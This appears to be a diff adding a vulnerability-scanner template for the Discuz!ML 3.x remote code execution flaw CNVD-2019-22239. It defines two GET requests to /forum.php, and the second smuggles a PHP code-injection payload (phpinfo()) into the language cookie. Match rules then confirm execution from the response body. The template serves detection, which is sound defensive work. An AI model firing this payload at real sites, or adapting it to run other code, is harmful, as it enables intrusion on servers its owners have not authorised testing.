@@ -1,0 +1,100 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-2290
+CVEId: CNVD-2019-22239
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: /forum.php
+    Headers: ""
+    PostData: ""
+    AdditionalParams: ""
+    Remark: 第1步：来源 POC 原始请求（匹配语义原样保留）
+    ExecuteCondition: ""
+  - Method: GET
+    Url: /forum.php
+    Headers: 'Cookie: {{{cookiepre}}}language=sc''.phpinfo().'''
+    PostData: ""
+    AdditionalParams: ""
+    Remark: 第2步：来源 POC 原始请求（匹配语义原样保留）
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: status
+    ResponseIndex: 0
+    Target: status
+    Condition: equals
+    Content: "200"
+    Logic: ""
+    SpecialRules: []
+  - MatchType: status
+    ResponseIndex: 1
+    Target: status
+    Condition: equals
+    Content: "200"
+    Logic: and
+    SpecialRules: []
+  - MatchType: text
+    ResponseIndex: 1
+    Target: body
+    Condition: contains
+    Content: PHP Version
+    Logic: and
+    SpecialRules: []
+  - MatchType: text
+    ResponseIndex: 1
+    Target: body
+    Condition: contains
+    Content: System
+    Logic: and
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 80
+Author: TestSecScan
+CweId: CWE-200
+CvssScore: "7.5"
+Fingerprint: ""
+Lang:
+  - php
+Tech:
+  - discuz
+Tags:
+  - rce
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: Discuz!ML 3.x RCE CNVD-2019-22239
+    Description: |-
+      July 11, 2019, Discuz! ML was found to have a remote code execution vulnerability that allows an attacker to exploit remote code execution by inserting a constructed payload into the language parameter in the cookie field of the request traffic.
+      判定依据：状态码 200；状态码 200；响应体包含 PHP Version；响应体包含 System（沿用来源 POC 的匹配语义）。
+      特征随目标版本/部署变化时可能漏报；命中后建议人工复核确认。
+    Solution: 升级到官方修复版本；对相关接口增加鉴权与参数校验；命中后按漏洞类型处置。
+    AffectedProducts: app=discuz || body="Powered by Discuz! X3.4"
+  en:
+    Name: Discuz!ML 3.x RCE CNVD-2019-22239
+    Description: |-
+      July 11, 2019, Discuz! ML was found to have a remote code execution vulnerability that allows an attacker to exploit remote code execution by inserting a constructed payload into the language parameter in the cookie field of the request traffic.
+      Judged with the source POC match semantics: status == 200 and status == 200 and response contains "PHP Version" and response contains "System".
+      Misses when the response signature changes by version; review after a hit.
+    Solution: Upgrade to the official fixed version; add authentication and parameter validation; remediate by vulnerability type after a hit.
+    AffectedProducts: DiscuzML
+PocType: yaml
+AddTime: 2026-10-02T00:00:00+08:00
+References: https://www.cnblogs.com/-mo-/p/11180396.html
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 2
+SearchText: ""
+Hash: ""
+Vip: 0
